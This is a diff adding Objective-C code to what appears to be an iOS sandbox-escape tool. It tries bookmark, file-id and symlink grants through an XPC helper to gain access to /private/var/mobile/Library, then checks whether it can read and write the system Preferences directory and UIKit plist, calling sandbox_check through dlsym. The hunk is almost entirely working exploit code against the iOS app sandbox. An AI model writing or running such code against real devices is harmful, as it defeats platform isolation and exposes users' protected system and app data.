@@ -539,3 +539,135 @@ NSDictionary *sharkbiteProbeSystemGroups(void) {
     SBLog(@"SystemGroup probe %@", summary);
     return @{ @"ok": @(successCount > 0), @"lines": lines };
 }
+
+
+// MARK: - Library ancestor token (plain bookmark / fid / symlink)
+
+static BOOL SBSandboxWriteAllowed(NSString *path) {
+    typedef int (*sb_check_fn)(pid_t, const char *, int, ...);
+    static sb_check_fn check;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{ check = (sb_check_fn)dlsym(RTLD_DEFAULT, "sandbox_check"); });
+    if (!check) return NO;
+    // SANDBOX_FILTER_PATH = 0 (variant), path as string
+    return check(getpid(), "file-write-data", 0, path.fileSystemRepresentation) == 0;
+}
+
+static BOOL SBTestDirAccess(NSString *targetDir, BOOL *outCanWrite, int *outErrno) {
+    int e = 0;
+    BOOL open = SBCanOpenDir(targetDir, &e);
+    if (outErrno) *outErrno = e;
+    BOOL w = access(targetDir.fileSystemRepresentation, W_OK) == 0;
+    if (!w) {
+        // try creating a harmless probe file to prove write access
+        NSString *probe = [targetDir stringByAppendingPathComponent:
+                           [NSString stringWithFormat:@".sharkbite_probe_%d", getpid()]];
+        int fd = open(probe.fileSystemRepresentation, O_CREAT | O_WRONLY | O_TRUNC, 0644);
+        if (fd >= 0) {
+            close(fd);
+            unlink(probe.fileSystemRepresentation);
+            w = YES;
+        }
+    }
+    if (outCanWrite) *outCanWrite = w;
+    return open;
+}
+
+static NSDictionary *SBTryOneAncestor(NSString *route, NSString *libraryDir) {
+    // route is already executed; this just tests the target
+    NSString *prefsDir = @"/private/var/mobile/Library/Preferences";
+    NSString *prefsFile = [prefsDir stringByAppendingPathComponent:@"com.apple.UIKit.plist"];
+    BOOL writeOK = NO; int e = 0;
+    BOOL openPrefs = SBTestDirAccess(prefsDir, &writeOK, &e);
+    BOOL r = access(prefsFile.fileSystemRepresentation, R_OK) == 0;
+    BOOL w = access(prefsFile.fileSystemRepresentation, W_OK) == 0;
+    BOOL sb = SBSandboxWriteAllowed(prefsFile);
+    NSString *line = [NSString stringWithFormat:@"%@ -> Prefs open=%d(err=%d) dirW=%d fileR=%d fileW=%d sandboxWrite=%d",
+                      route, openPrefs, e, writeOK, r, w, sb];
+    SBLog(@"%@", line);
+    return @{ @"line": line, @"ok": @(writeOK || w || openPrefs) };
+}
+
+BOOL sharkbiteTryLibraryAncestorGrant(NSString *targetDir, NSString **outMethod) {
+    // targetDir must be under /private/var/mobile/Library; grant the Library root.
+    NSString *library = @"/private/var/mobile/Library";
+    NSDictionary *conn = hd_connect() ?: @{};
+    if (![conn[@"ok"] boolValue]) return NO;
+
+    // 1) plain bookmark of Library
+    NSDictionary *plain = hd_grant(library) ?: @{};
+    BOOL pOK = [plain[@"ok"] boolValue];
+    SBLog(@"library ancestor plain bookmark: ok=%d err=%@", pOK, plain[@"error"] ?: @"");
+    if (pOK) {
+        BOOL w = NO; int e = 0;
+        BOOL open = SBTestDirAccess(targetDir, &w, &e);
+        if (open || w) {
+            if (outMethod) *outMethod = @"hotd0g/library-plain";
+            return YES;
+        }
+    }
+
+    // 2) LocalStorage fid of Library directory
+    NSDictionary *fid = hd_fid_grant(library) ?: @{};
+    BOOL fOK = [fid[@"ok"] boolValue];
+    SBLog(@"library ancestor fid: ok=%d err=%@", fOK, fid[@"error"] ?: fid[@"detail"] ?: @"");
+    if (fOK) {
+        BOOL w = NO; int e = 0;
+        BOOL open = SBTestDirAccess(targetDir, &w, &e);
+        if (open || w) {
+            if (outMethod) *outMethod = @"hotd0g/library-fid";
+            return YES;
+        }
+    }
+
+    // 3) symlink inside own container -> Library
+    if (sharkbiteTrySymlinkGrant(library, NULL)) {
+        BOOL w = NO; int e = 0;
+        BOOL open = SBTestDirAccess(targetDir, &w, &e);
+        if (open || w) {
+            if (outMethod) *outMethod = @"hotd0g/library-symlink";
+            return YES;
+        }
+    }
+    return NO;
+}
+
+NSDictionary *sharkbiteProbeLibraryAncestor(void) {
+    NSMutableArray<NSString *> *lines = [NSMutableArray array];
+    NSString *library = @"/private/var/mobile/Library";
+    NSDictionary *conn = hd_connect() ?: @{};
+    if (![conn[@"ok"] boolValue]) {
+        [lines addObject:[NSString stringWithFormat:@"XPC connect failed: %@", conn[@"error"] ?: @"?"]];
+        return @{ @"ok": @NO, @"lines": lines };
+    }
+    [lines addObject:@"XPC: connected"];
+
+    // baseline before any grant
+    BOOL w0 = NO; int e0 = 0;
+    BOOL open0 = SBTestDirAccess(@"/private/var/mobile/Library/Preferences", &w0, &e0);
+    [lines addObject:[NSString stringWithFormat:@"baseline: Prefs open=%d(err=%d) W=%d", open0, e0, w0]];
+
+    // 1) plain bookmark route
+    SBLog(@"Library probe: plain bookmark hd_grant(%@)", library);
+    NSDictionary *plain = hd_grant(library) ?: @{};
+    SBLog(@"Library probe plain: ok=%d stage=%@ error=%@ token=%@", [plain[@"ok"] boolValue],
+          plain[@"stage"] ?: @"", plain[@"error"] ?: @"", plain[@"tokenClass"] ?: @"none");
+    NSDictionary *r1 = SBTryOneAncestor(@"plain-bookmark(Library)", library);
+    [lines addObject:r1[@"line"]];
+    if ([r1[@"ok"] boolValue]) return @{ @"ok": @YES, @"lines": lines };
+
+    // 2) LocalStorage fid route
+    SBLog(@"Library probe: fid hd_fid_grant(%@)", library);
+    NSDictionary *fid = hd_fid_grant(library) ?: @{};
+    SBLog(@"Library probe fid: ok=%d err=%@", [fid[@"ok"] boolValue], fid[@"error"] ?: fid[@"detail"] ?: @"");
+    NSDictionary *r2 = SBTryOneAncestor(@"fid(Library)", library);
+    [lines addObject:r2[@"line"]];
+    if ([r2[@"ok"] boolValue]) return @{ @"ok": @YES, @"lines": lines };
+
+    // 3) symlink inside own Documents -> Library
+    BOOL sl = sharkbiteTrySymlinkGrant(library, NULL);
+    NSDictionary *r3 = SBTryOneAncestor([NSString stringWithFormat:@"symlink(Library) grant=%d", sl], library);
+    [lines addObject:r3[@"line"]];
+    BOOL any = [r3[@"ok"] boolValue];
+    return @{ @"ok": @(any), @"lines": lines };
+}
